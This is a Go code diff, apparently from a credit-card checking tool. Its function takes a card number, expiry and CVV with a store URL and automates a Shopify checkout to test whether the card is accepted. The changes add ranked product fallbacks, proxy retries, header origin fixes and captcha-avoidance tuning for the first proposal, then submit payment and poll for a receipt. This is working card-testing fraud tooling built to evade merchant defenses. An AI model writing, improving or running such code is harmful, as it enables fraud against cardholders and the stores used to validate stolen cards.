+		if rateLimited {
+			return cartAttemptResult{Status: lastStatus, Err: lastErr, RateLimited: true}
+		}
+
+		// Bounded form fallback to /cart/add. It is only accepted when /cart.js
+		// conclusively shows the requested line; an HTML 200 never counts.
+		if ctx.Err() == nil && (lastStatus == 200 || lastStatus == 400 || lastStatus == 404 || lastStatus == 405 || lastStatus == 0) {
+			formBody := []byte(fmt.Sprintf("id=%s&quantity=1", vid))
+			st, _, err := postOnce(cartFormURL, formBody, "application/x-www-form-urlencoded")
+			lastStatus, lastErr = st, err
+			if err == nil && st >= 200 && st < 400 {
+				present, conclusive := verifyCartVariant(ctx, c, ourl, vid, ua, acceptLang, referer)
+				if conclusive && present {
+					return cartAttemptResult{OK: true, Status: st}
+				}
+				return cartAttemptResult{Status: st, Err: errors.New("cart /cart/add returned without a verified cart line")}
+			}
+		}
+		return cartAttemptResult{
+			Status:  lastStatus,
+			Err:     lastErr,
+			SoldOut: soldOutHint(lastStatus, lastBody) || lastStatus == 422,
+		}
 	}
 
 	// - Step 2a: storefront warm-up (once per card) -
@@ -3193,17 +3031,49 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		}
 	}
 
-	cartOK, cartStatus, cartErr := doCartAdd(client, variantID)
-	if !cartOK && proxyURL != "" && ctx.Err() == nil {
-		// Retry without proxy
-		markProxyBadIfFault(proxyURL, cartErr)
-		clientNP, npErr := newFallbackClient(ua.TLS, jar, 7)
-		if npErr == nil {
-			cartOK, cartStatus, cartErr = doCartAdd(clientNP, variantID)
-			if cartOK {
-				client = clientNP // use the no-proxy client going forward
+	cartOK := false
+	cartStatus := 0
+	var cartErr error
+	// Extra ranked candidates are only tried on a definitive sold-out/invalid
+	// variant outcome and only while enough budget remains for checkout,
+	// proposal, vault, submit and poll.
+	const extraCandidateMinBudget = 15 * time.Second
+	for ci, cand := range productCandidates {
+		if ctx.Err() != nil {
+			break
+		}
+		if ci > 0 {
+			if ctxBudgetRemaining(ctx, extraCandidateMinBudget) <= 0 {
+				break
+			}
+			prod = cand
+			variantID = cand.VariantID
+			requiresShipping = cand.RequiresShipping
+			_, cartReferer = candidateReferer(cand)
+		}
+		res := doCartAdd(client, variantID, cartReferer)
+		if !res.OK && proxyURL != "" && ctx.Err() == nil && !res.RateLimited {
+			// Retry without proxy for this candidate before burning the next one.
+			markProxyBadIfFault(proxyURL, res.Err)
+			if clientNP, npErr := newFallbackClient(ua.TLS, jar, 7); npErr == nil {
+				res2 := doCartAdd(clientNP, variantID, cartReferer)
+				if res2.OK {
+					client = clientNP // use the no-proxy client going forward
+					proxyURL = ""
+					proxyStr = ""
+					res = res2
+				}
 			}
 		}
+		cartOK, cartStatus, cartErr = res.OK, res.Status, res.Err
+		if cartOK {
+			break
+		}
+		if !res.SoldOut || res.RateLimited || ctx.Err() != nil {
+			break
+		}
+		log.Printf("[cart] candidate %d/%d variant=%s unavailable (%v) - trying next ranked candidate",
+			ci+1, len(productCandidates), variantID, res.Err)
 	}
 	if !cartOK {
 		if ctx.Err() != nil {
@@ -3495,13 +3365,27 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		return CheckResult{Success: false, Response: "Failed to get session token", Gateway: gateway, Price: totalPrice, Currency: currency}
 	}
 
+	// Keep the GraphQL origin/referer on the host that actually served the
+	// checkout page. A storefront redirect (or custom checkout domain) can
+	// otherwise leave Origin and the cookie jar disagreeing with the page.
+	checkoutOrigin := ""
+	if envEnabled("SHOPMOD_ORIGIN_ADOPT", true) {
+		checkoutOrigin = checkoutOriginFromURL(checkoutFinalURL)
+	}
+	if checkoutOrigin == "" {
+		checkoutOrigin = originFromURL(ourl)
+	}
+	if checkoutOrigin == "" {
+		checkoutOrigin = "https://" + parseHostname(ourl)
+	}
+
 	// Build checkout-specific headers
 	gqlHeaders := map[string]string{
 		"user-agent":                   ua.UA,
 		"accept":                       "application/json, text/plain, */*",
 		"accept-language":              acceptLang,
 		"content-type":                 "application/json",
-		"origin":                       ourl,
+		"origin":                       checkoutOrigin,
 		"referer":                      checkoutFinalURL,
 		"shopify-checkout-client":      "checkout-web/1.0",
 		"shopify-checkout-source":      fmt.Sprintf(`id="%s", type="cn"`, checkoutToken),
@@ -3531,7 +3415,7 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		gqlHeaders["x-checkout-web-source-id"] = sourceToken
 	}
 
-	gqlURL := fmt.Sprintf("https://%s/checkouts/unstable/graphql", parseHostname(ourl))
+	gqlURL := strings.TrimRight(checkoutOrigin, "/") + "/checkouts/unstable/graphql"
 
 	// - First-Proposal identity shape (A/B via env) -
 	// Most captcha blocks fire on the very FIRST Proposal. The real checkout
@@ -3665,13 +3549,12 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		"queueToken":   queueToken,
 		"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
 		"delivery": map[string]interface{}{
-			"deliveryLines":                 buildDeliveryLines(requiresShipping),
-			"noDeliveryRequired":            noDeliveryReq,
-			"useProgressiveRates":           false,
-			"supportsSplitShipping":         true,
+			"deliveryLines":         buildDeliveryLines(requiresShipping),
+			"noDeliveryRequired":    noDeliveryReq,
+			"useProgressiveRates":   false,
+			"supportsSplitShipping": true,
 		},
-		"deliveryExpectations": map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
-		"merchandise":          map[string]interface{}{"merchandiseLines": merchandiseLines},
+		"merchandise": map[string]interface{}{"merchandiseLines": merchandiseLines},
 		"payment": map[string]interface{}{
 			"totalAmount":  map[string]interface{}{"any": true},
 			"paymentLines": []interface{}{},
@@ -3785,8 +3668,11 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		if negotiationWaited+d > negotiationWaitBudget {
 			return false
 		}
+		if d > ctxBudgetRemaining(ctx, cardTailReserve) {
+			return false
+		}
 		negotiationWaited += d
-		return opsSleepCtx(ctx, d)
+		return opsSleepCtxBounded(ctx, d, cardTailReserve)
 	}
 
 	// Apply a fixable negotiation error. Returns false when the error
@@ -4319,9 +4205,9 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 					"expectedTotalPrice":     map[string]interface{}{"any": true},
 					"destinationChanged":     true,
 				}},
-				"noDeliveryRequired":            []interface{}{},
-				"useProgressiveRates":           false,
-				"supportsSplitShipping":         true,
+				"noDeliveryRequired":    []interface{}{},
+				"useProgressiveRates":   false,
+				"supportsSplitShipping": true,
 			}
 		} else {
 			if dl, ok := deliveryVars["delivery"].(map[string]interface{}); ok {
@@ -4821,9 +4707,9 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 				"expectedTotalPrice":     map[string]interface{}{"any": true},
 				"destinationChanged":     true,
 			}},
-			"noDeliveryRequired":            []interface{}{},
-			"useProgressiveRates":           false,
-			"supportsSplitShipping":         true,
+			"noDeliveryRequired":    []interface{}{},
+			"useProgressiveRates":   false,
+			"supportsSplitShipping": true,
 		}
 	} else {
 		submitDelivery = map[string]interface{}{
@@ -4848,9 +4734,9 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 				"expectedTotalPrice":     map[string]interface{}{"value": map[string]interface{}{"amount": shippingAmount, "currencyCode": currency}},
 				"destinationChanged":     false,
 			}},
-			"noDeliveryRequired":            []interface{}{},
-			"useProgressiveRates":           true,
-			"supportsSplitShipping":         true,
+			"noDeliveryRequired":    []interface{}{},
+			"useProgressiveRates":   true,
+			"supportsSplitShipping": true,
 		}
 	}
 
@@ -5108,7 +4994,7 @@ submitLoop:
 			if isTimeoutErr(err) && attempt < submitMaxAttempts-1 {
 				continue
 			}
-			return CheckResult{Success: false, Response: "Submit error: " + err.Error(), Gateway: gateway, Price: totalPrice, Currency: currency}
+			return CheckResult{Success: false, Response: "Submit error: " + err.Error(), NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}
 		}
 
 		if isCaptchaRequired(submitText) {
@@ -5154,7 +5040,7 @@ submitLoop:
 		if typeName == "Throttled" || typeName == "TooManyRequests" {
 			if !submitBodyHasReceipt(submitResult, submitText) {
 				if attempt < submitMaxAttempts-1 {
-					if !opsSleepCtx(ctx, submitThrottleDelay(submitResult)) {
+					if !opsSleepCtxBounded(ctx, submitThrottleDelay(submitResult), cardTailReserve) {
 						return opsAbortResult(ctx, gateway, totalPrice, currency)
 					}
 					continue
@@ -5187,12 +5073,12 @@ submitLoop:
 			// Rate limited, or a seller computation that had not
 			// finished yet: wait and resubmit with a fresh token.
 			if submitHasPendingTerms(submitErrs) {
-				if !opsSleepCtx(ctx, submitPendingPollDelay(submitText)) {
+				if !opsSleepCtxBounded(ctx, submitPendingPollDelay(submitText), cardTailReserve) {
 					return opsAbortResult(ctx, gateway, totalPrice, currency)
 				}
 				refreshSubmitAmounts(submitText)
 			} else {
-				if !opsSleepCtx(ctx, submitRetryDelay) {
+				if !opsSleepCtxBounded(ctx, submitRetryDelay, cardTailReserve) {
 					return opsAbortResult(ctx, gateway, totalPrice, currency)
 				}
 			}
@@ -5281,7 +5167,7 @@ submitLoop:
 			receiptID = pollReceiptID(body)
 		}
 		if receiptID == "" {
-			return CheckResult{Success: false, Response: "No receipt ID", Gateway: gateway, Price: totalPrice, Currency: currency}, true
+			return CheckResult{Success: false, Response: "No receipt ID", NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}, true
 		}
 
 		// Poll for the receipt verdict (Python parity: up to 8 polls, a
@@ -5301,7 +5187,7 @@ submitLoop:
 			return res
 		}
 		// Python: "if not receipt: return False, 'No receipt in submit response'"
-		return CheckResult{Success: false, Response: "SubmitSuccess but no receipt", Gateway: gateway, Price: totalPrice, Currency: currency}
+		return CheckResult{Success: false, Response: "SubmitSuccess but no receipt", NoRetry: true, Gateway: gateway, Price: totalPrice, Currency: currency}
 
 	case "SubmitFailed":
 		reason := fmt.Sprintf("%v", submitResult["reason"])
@@ -5380,11 +5266,10 @@ submitLoop:
 									"expectedTotalPrice":     map[string]interface{}{"any": true},
 									"destinationChanged":     true,
 								}},
-								"noDeliveryRequired":            []interface{}{},
-								"useProgressiveRates":           false,
-								"supportsSplitShipping":         true,
+								"noDeliveryRequired":    []interface{}{},
+								"useProgressiveRates":   false,
+								"supportsSplitShipping": true,
 							},
-							"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
 							"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
 							"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": addr.CountryCode, "lastName": "", "zoneCode": addr.ZoneCode, "phone": ""}}},
 							"buyerIdentity":         proposalVars["buyerIdentity"],
@@ -5432,9 +5317,9 @@ submitLoop:
 								"expectedTotalPrice":     map[string]interface{}{"any": true},
 								"destinationChanged":     true,
 							}},
-							"noDeliveryRequired":            []interface{}{},
-							"useProgressiveRates":           false,
-							"supportsSplitShipping":         true,
+							"noDeliveryRequired":    []interface{}{},
+							"useProgressiveRates":   false,
+							"supportsSplitShipping": true,
 						}
 					}
 					dsd := map[string]interface{}{"query": mutationSubmit, "variables": dsv, "operationName": "SubmitForCompletion"}
@@ -5496,11 +5381,10 @@ submitLoop:
 								"expectedTotalPrice":     map[string]interface{}{"any": true},
 								"destinationChanged":     false,
 							}},
-							"noDeliveryRequired":            []interface{}{},
-							"useProgressiveRates":           false,
-							"supportsSplitShipping":         true,
+							"noDeliveryRequired":    []interface{}{},
+							"useProgressiveRates":   false,
+							"supportsSplitShipping": true,
 						},
-						"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
 						"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
 						"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": addr.CountryCode, "lastName": "", "zoneCode": addr.ZoneCode, "phone": ""}}},
 						"buyerIdentity":         proposalVars["buyerIdentity"],
@@ -5731,11 +5615,10 @@ submitLoop:
 								"expectedTotalPrice":     map[string]interface{}{"any": true},
 								"destinationChanged":     true,
 							}},
-							"noDeliveryRequired":            []interface{}{},
-							"useProgressiveRates":           false,
-							"supportsSplitShipping":         true,
+							"noDeliveryRequired":    []interface{}{},
+							"useProgressiveRates":   false,
+							"supportsSplitShipping": true,
 						},
-						"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
 						"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
 						"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": fbAddr.CountryCode, "lastName": "", "zoneCode": fbAddr.ZoneCode, "phone": ""}}},
 						"buyerIdentity":         proposalVars["buyerIdentity"],
@@ -6082,9 +5965,18 @@ submitLoop:
 							}
 						}
 					}
-					// Fallback: fetch a physical product and re-run full checkout
-					physProd, physErr := fetchProductsPhysicalWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
-					if physErr == nil && physProd != nil && physProd.VariantID != "" {
+					// Fallback: fetch a physical candidate and re-run full checkout
+					physCands, _, physErr := fetchProductCandidatesWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
+					var physProd *ProductResult
+					if physErr == nil {
+						for _, pc := range physCands {
+							if pc != nil && pc.RequiresShipping && pc.VariantID != "" {
+								physProd = pc
+								break
+							}
+						}
+					}
+					if physProd != nil {
 						return processCardTraced(ctx, cc, mes, ano, cvv, siteURL, physProd, proxyStr, true, trace)
 					}
 				}
